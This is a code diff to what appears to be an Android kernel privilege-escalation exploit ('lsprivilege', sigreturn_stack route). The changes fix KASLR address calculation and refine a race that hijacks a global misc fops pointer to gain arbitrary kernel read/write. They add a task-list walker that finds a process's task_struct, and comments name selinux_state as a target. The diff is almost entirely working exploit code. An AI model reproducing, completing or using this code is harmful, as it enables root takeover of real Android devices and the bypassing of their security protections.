@@ -114,6 +114,7 @@ namespace lsprivilege::route::sigreturn_stack {
 #include <ucontext.h>
 
 #include <atomic>
+#include <cstdarg>
 #include <cstdio>
 #include <ctime>
 #include <optional>
@@ -187,7 +188,6 @@ namespace lsprivilege::route::sigreturn_stack {
             std::atomic<uintptr_t> holder_table{0};
             uintptr_t slide = 0;
             uintptr_t image_base = 0;
-            uintptr_t phys_base = 0;
             profile::SigreturnLayout layout{};
             int32_t channel_fd = -1;
             std::array<int32_t, 96> candidates{};
@@ -209,8 +209,11 @@ namespace lsprivilege::route::sigreturn_stack {
             return state().image_base + static_cast<uintptr_t>(off);
         }
 
+        /* Kernel-image data (selinux_state, ashmem_misc.fops, ...) is only
+         * validly addressable through the KASLR image mapping on this build;
+         * the linear/physical alias points at unrelated memory. */
         uintptr_t image_alias(uint64_t off) {
-            return state().phys_base + static_cast<uintptr_t>(off) + state().slide;
+            return state().image_base + static_cast<uintptr_t>(off);
         }
 
         bool is_kernel_ptr(uintptr_t value) {
@@ -686,8 +689,8 @@ namespace lsprivilege::route::sigreturn_stack {
                             candidate;
                 }
                 uint64_t got = 0;
-                if (!read_u64(candidate, misc_fops, &got) ||
-                    got != state().holder_table.load()) {
+                const bool read_ok = read_u64(candidate, misc_fops, &got);
+                if (!read_ok || got != state().holder_table.load()) {
                     continue;
                 }
                 fd = candidate;
@@ -726,21 +729,45 @@ namespace lsprivilege::route::sigreturn_stack {
             int32_t calls = 0;
             int32_t successes = 0;
             for (int32_t attempt = 1; attempt <= kSigreturnAttempts; attempt++) {
-                if (!arm_and_walk(race, base, state().holder_table.load(), misc,
-                                  attempt)) {
-                    break;
-                }
+                const bool armed = arm_and_walk(
+                    race, base, state().holder_table.load(), misc, attempt);
                 calls = race->consumer_calls.load();
-                successes = race->consumer_success.load();
+                if (!armed) break;
                 if (calls > 0 && successes > 0) break;
             }
             if (calls_out) *calls_out = calls;
             if (successes_out) *successes_out = successes;
-            if (acquire_channel(misc, real)) return true;
+            const bool acquired = acquire_channel(misc, real);
+            if (acquired) return true;
             /* The global fops may still point at the holder table. Restore it
              * with the same primitive before reporting the missed race. */
             (void) arm_and_walk(race, base, real, misc, kSigreturnAttempts + 1);
             return false;
+        }
+
+        uintptr_t find_task_by_pid(pid_t pid) {
+            if (state().channel_fd < 0) return 0;
+            const profile::kernel_offsets *values =
+                    session::g_exploit_session.profile.values();
+            if (!values) return 0;
+            const uintptr_t tasks_off = values->task.tasks;
+            const uintptr_t pid_off = values->task.pid;
+            const uintptr_t init_tasks =
+                    image_alias(values->offsets.init_task + tasks_off);
+            uint64_t next = 0;
+            if (!read_u64(state().channel_fd, init_tasks, &next)) return 0;
+            for (int32_t i = 0; i < 8192 && next && next != init_tasks; i++) {
+                const uintptr_t task = next - tasks_off;
+                uint32_t found = 0;
+                if (configfs_read_once(state().channel_fd, task + pid_off, &found,
+                                       sizeof(found)) ==
+                            static_cast<ssize_t>(sizeof(found)) &&
+                    found == static_cast<uint32_t>(pid)) {
+                    return task;
+                }
+                if (!read_u64(state().channel_fd, next, &next)) break;
+            }
+            return 0;
         }
 
         bool apply_request(int32_t fd, const memory::WriteRequest &request) {
@@ -748,8 +775,7 @@ namespace lsprivilege::route::sigreturn_stack {
             if (request.mode == memory::WriteMode::Zero) {
                 if (request.preserve_child) {
                     const uint8_t zero = 0;
-                    return write_bytes(fd, request.target + state().slide, &zero,
-                                       sizeof(zero));
+                    return write_bytes(fd, request.target, &zero, sizeof(zero));
                 }
                 const uint64_t zeros[1] = {0};
                 return write_bytes(fd, request.target, zeros, sizeof(zeros));
@@ -794,8 +820,6 @@ namespace lsprivilege::route::sigreturn_stack {
             state().layout = layout;
             state().image_base =
                     profile.image_text_base(kernel::KIMAGE_TEXT_BASE) + state().slide;
-            state().phys_base = kernel::P0_PAGE_OFFSET +
-                                session::g_exploit_session.addresses.phys_load();
         }
     } // namespace
 
@@ -808,7 +832,7 @@ namespace lsprivilege::route::sigreturn_stack {
 
     RouteStatus SigreturnStackRoute::execute() noexcept {
         if (!request || !race) return status;
-        if (state().image_base == 0 || state().phys_base == 0) {
+        if (state().image_base == 0) {
             /* The slide hook must run before the first write. */
             (void) fail(31, EINVAL);
             status.code = ROUTE_DIRTY_FAILURE;
@@ -971,6 +995,18 @@ namespace lsprivilege::route::sigreturn_stack {
 
 namespace lsprivilege::route {
 #if defined(__ANDROID__)
+    uintptr_t sigreturn_find_task(pid_t pid) {
+        return sigreturn_stack::find_task_by_pid(pid);
+    }
+
+    uintptr_t sigreturn_image_address(uint64_t image_offset) {
+        return sigreturn_stack::image_alias(image_offset);
+    }
+
+    bool sigreturn_is_kernel_address(uintptr_t value) {
+        return value >= 0xffff000000000000ULL;
+    }
+
     namespace {
         /* Local race lifecycle: the sigreturn module starts the same
          * owner/consumer workers but owns the trigger and join order, so the
@@ -1079,6 +1115,14 @@ namespace lsprivilege::route {
     Status sigreturn_attack_write(session::ExploitSession &,
                                   const memory::WriteRequest &) {
         return false;
+    }
+
+    uintptr_t sigreturn_image_address(uint64_t) { return 0; }
+
+    uintptr_t sigreturn_find_task(pid_t) { return 0; }
+
+    bool sigreturn_is_kernel_address(uintptr_t value) {
+        return value >= 0xffff000000000000ULL;
     }
 
     route::RouteStatus do_sigreturn_fake_lock_route(
